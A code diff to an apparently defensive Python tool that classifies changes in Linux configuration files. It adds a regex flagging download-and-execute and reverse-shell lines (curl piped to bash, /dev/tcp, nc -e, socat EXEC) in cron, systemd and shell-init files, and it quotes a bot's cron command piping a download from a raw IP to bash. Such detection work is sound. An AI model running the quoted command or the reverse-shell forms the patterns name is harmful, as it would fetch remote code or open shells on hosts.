@@ -496,6 +496,8 @@ def lines(text: str, sudoers: bool = False) -> Parsed:
 
 
 # ── clasificación ────────────────────────────────────────────────────────────
+_RUNS_COMMANDS = {"cron", "cron_spool", "at_jobs", "anacron", "rc_local", "rc_local_rhel", "shell_init",
+                  "shell_init_rhel", "user_shell_init", "motd", "systemd", "systemd_user"}
 _ANALYZERS = {
     "apt_sources": apt_sources, "apt_conf": apt_conf, "systemd": systemd_unit,
     "authorized_keys_root": authorized_keys, "authorized_keys_users": authorized_keys, "ssh_ca": authorized_keys,
@@ -581,6 +583,33 @@ def _diff(before: Parsed | None, after: Parsed | None) -> tuple[tuple, tuple]:
     a = set(after.canon) if after and after.ok else set()
     b = set(before.canon) if before and before.ok else set()
     return tuple(sorted(a - b, key=repr)), tuple(sorted(b - a, key=repr))
+
+
+# Una línea que trae código de la red (o lo desempaqueta) y lo ejecuta, o abre un canal hacia fuera: lo que deja un
+# bot en cron (señuelo, B83: `curl -s 195.24.237.240/.x/black3 | bash` cada 30 min). Ningún administrador programa
+# eso: lo que instala un paquete va por el gestor de paquetes, no por una tubería a un intérprete.
+_FETCH = r"(?:curl|wget|fetch|lwp-download|lwp-request|GET|tftp|ftp|python3?\s+-c\s+\S*urllib|busybox\s+wget)"
+_SHELLS = r"(?:sudo\s+)?(?:/\S*/)?(?:ba|da|z|k|c|tc|fi)?sh\b|(?:/\S*/)?(?:python[0-9.]*|perl|php|ruby|node)\b"
+_DOWNLOAD_EXEC_RE = re.compile(
+    rf"\b{_FETCH}\b[^|;&]*\|\s*(?:{_SHELLS})"                          # curl … | bash
+    rf"|(?:{_SHELLS})\s+(?:-c\s+)?[\"']?\s*[<$]\(\s*{_FETCH}\b"          # bash <(curl …), bash -c "$(curl …)"
+    r"|\bbase64\s+(?:-d|--decode|-D)\b[^|;&]*\|\s*(?:" + _SHELLS + r")"  # echo … | base64 -d | sh
+    r"|/dev/(?:tcp|udp)/"                                                 # bash -i >& /dev/tcp/…
+    r"|\b(?:nc|ncat|netcat)\b[^|;&]*\s-[ce]\s"                            # nc … -e /bin/sh
+    r"|\bsocat\b[^|;&]*\b(?:EXEC|SYSTEM):"                                # socat TCP:…:4444 EXEC:/bin/sh
+    r"|\|\s*(?:/\S*/)?(?:ba|da|z)?sh\s+-i\b"                               # mkfifo f; cat f | sh -i 2>&1 | nc …
+    r"|\b(?:python[0-9.]*|perl|ruby|php)\s+-[cer]\s+.*\bsocket\b", re.I)   # python -c 'import socket,pty…'
+
+
+def download_exec(items) -> list:
+    """Las líneas añadidas que bajan código y lo ejecutan (o abren un canal de vuelta)."""
+    out = []
+    for i in items or ():
+        text = i if isinstance(i, str) else (i[2] if isinstance(i, tuple) and len(i) == 3 and
+                                             str(i[1]).startswith("Exec") else None)   # unidad: [Service] ExecStart=
+        if isinstance(text, str) and _DOWNLOAD_EXEC_RE.search(text):
+            out.append(i)
+    return out
 
 
 def _short(items, n: int = 3) -> str:
@@ -711,6 +740,9 @@ def classify(group: str, before: Parsed | None, after: Parsed | None) -> Change 
             return Change("high" if runs else "med", tr("device rule changed{runs}: {items}",
                           runs=tr(" (runs a command)") if runs else "", items=_short(runs or added)), added, removed)
         return Change("low", tr("device rule removed: {items}", items=_short(removed)), added, removed)
+    if group in _RUNS_COMMANDS and download_exec(added):
+        return Change("crit", tr("a command that downloads code and runs it (or opens a channel out) was planted: "
+                                 "{items}", items=_short(download_exec(added))), added, removed)
     if group in ("at_jobs", "anacron"):
         if added:
             return Change("high", tr("new scheduled command: {items}", items=_short(added)), added, removed)
@@ -752,7 +784,7 @@ def classify(group: str, before: Parsed | None, after: Parsed | None) -> Change 
             return Change("crit", tr("{group} grants something new: {items}", group=group, items=_short(added)),
                           added, removed)
         return Change("med", tr("{group} lost entries: {items}", group=group, items=_short(removed)), added, removed)
-    if group == "cron":
+    if group in ("cron", "cron_spool"):
         if added:
             return Change("high", tr("new scheduled command: {items}", items=_short(added)), added, removed)
         return Change("low", tr("scheduled command removed: {items}", items=_short(removed)), added, removed)
